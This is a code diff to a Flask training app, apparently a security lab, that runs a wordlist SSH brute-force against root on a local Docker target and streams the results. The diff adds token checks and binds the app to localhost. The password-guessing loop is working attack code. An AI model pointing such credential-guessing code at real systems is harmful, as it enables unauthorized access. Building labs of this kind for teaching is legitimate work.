@@ -1,19 +1,35 @@
-from flask import Flask, render_template_string, Response
-import paramiko
-import time
 import json
+import time
+from flask import Flask, Response, abort, render_template_string
+import paramiko
 
-app = Flask(__name__)
+try:
+    from .lab_security import (
+        LOCAL_BIND_HOST,
+        configure_lab_security,
+        verify_lab_request,
+    )
+except ImportError:
+    from lab_security import (
+        LOCAL_BIND_HOST,
+        configure_lab_security,
+        verify_lab_request,
+    )
 
+LAB_PORT = 5003
 TARGET_HOST = "127.0.0.1"
 TARGET_PORT = 2222
 USERNAME = "root"
 COMMON_PASSWORDS = ["123456", "password", "admin", "toor", "root", "letmein", "qwerty"]
 
+app = Flask(__name__)
+LAB_TOKEN = configure_lab_security(app, LAB_PORT)
+
 PAGE = """
 <!DOCTYPE html>
 <html>
 <head>
+    <meta charset="UTF-8">
     <title>NETRA — SSH Weak Credentials Lab</title>
     <style>
         body { background: #0A0E1A; color: #E0E0E0; font-family: 'Courier New', monospace; padding: 40px; }
@@ -42,13 +58,15 @@ PAGE = """
     </div>
 
 <script>
+const LAB_TOKEN = {{ lab_token | tojson }};
+
 function startAttack() {
     const btn = document.getElementById('startBtn');
     const term = document.getElementById('terminal');
     btn.disabled = true;
     term.textContent = '';
 
-    const source = new EventSource('/exploit/stream');
+    const source = new EventSource('/exploit/stream?token=' + encodeURIComponent(LAB_TOKEN));
     source.onmessage = function(event) {
         const data = JSON.parse(event.data);
         const span = document.createElement('div');
@@ -63,6 +81,10 @@ function startAttack() {
         }
     };
     source.onerror = function() {
+        const span = document.createElement('div');
+        span.className = 'line-fail';
+        span.textContent = '[!] Connection error or unauthorized stream.';
+        term.appendChild(span);
         source.close();
         btn.disabled = false;
     };
@@ -72,16 +94,23 @@ function startAttack() {
 </html>
 """
 
+
 @app.route("/")
 def index():
-    return render_template_string(PAGE)
+    return render_template_string(PAGE, lab_token=LAB_TOKEN)
+
 
 def sse_event(text, event_type="info", done=False):
     payload = json.dumps({"text": text, "type": event_type, "done": done})
     return f"data: {payload}\n\n"
 
+
 @app.route("/exploit/stream")
 def exploit_stream():
+    ok, err = verify_lab_request(LAB_TOKEN, LAB_PORT)
+    if not ok:
+        abort(403, description=err)
+
     def generate():
         yield sse_event(f"[*] Target: {TARGET_HOST}:{TARGET_PORT}  User: {USERNAME}")
         yield sse_event(f"[*] Loaded {len(COMMON_PASSWORDS)} common passwords\n")
@@ -92,25 +121,35 @@ def exploit_stream():
             time.sleep(0.5)
 
             client = paramiko.SSHClient()
+            # Ephemeral Docker lab containers regenerate host keys on rebuild;
+            # target is strictly pinned to 127.0.0.1:2222.
             client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
             try:
                 client.connect(
-                    TARGET_HOST, port=TARGET_PORT, username=USERNAME,
-                    password=pwd, timeout=4, banner_timeout=4
+                    TARGET_HOST,
+                    port=TARGET_PORT,
+                    username=USERNAME,
+                    password=pwd,
+                    timeout=4,
+                    banner_timeout=4,
+                    allow_agent=False,
+                    look_for_keys=False,
                 )
                 yield sse_event(f"[+] SUCCESS — Login accepted with password: '{pwd}'", "success")
                 yield sse_event(f"[+] Full shell access now possible with root:{pwd}", "success", done=True)
-                client.close()
                 return
             except paramiko.AuthenticationException:
                 yield sse_event(f"[-] Failed: {pwd}", "fail")
-            except Exception as e:
-                yield sse_event(f"[!] Connection error: {e}", "fail", done=True)
+            except Exception as exc:
+                yield sse_event(f"[!] Connection error: {exc}", "fail", done=True)
                 return
+            finally:
+                client.close()
 
         yield sse_event("[*] Wordlist exhausted — no weak password matched.", "info", done=True)
 
     return Response(generate(), mimetype="text/event-stream")
 
+
 if __name__ == "__main__":
-    app.run(host="0.0.0.0", port=5003, debug=False, threaded=True)
+    app.run(host=LOCAL_BIND_HOST, port=LAB_PORT, debug=False, threaded=True)
